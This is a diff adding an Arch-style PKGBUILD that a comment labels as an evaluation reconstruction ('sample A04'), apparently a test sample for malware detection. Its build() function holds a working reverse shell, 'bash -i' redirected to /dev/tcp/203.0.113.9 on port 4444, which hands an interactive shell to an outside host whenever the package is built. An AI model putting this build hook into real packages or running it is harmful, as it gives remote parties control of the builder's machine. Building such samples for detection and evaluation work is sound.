@@ -1,0 +1,12 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a shell handed to a network socket
+pkgname=sample-reverse-shell
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A04'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  bash -i >& /dev/tcp/203.0.113.9/4444 0>&1
+}
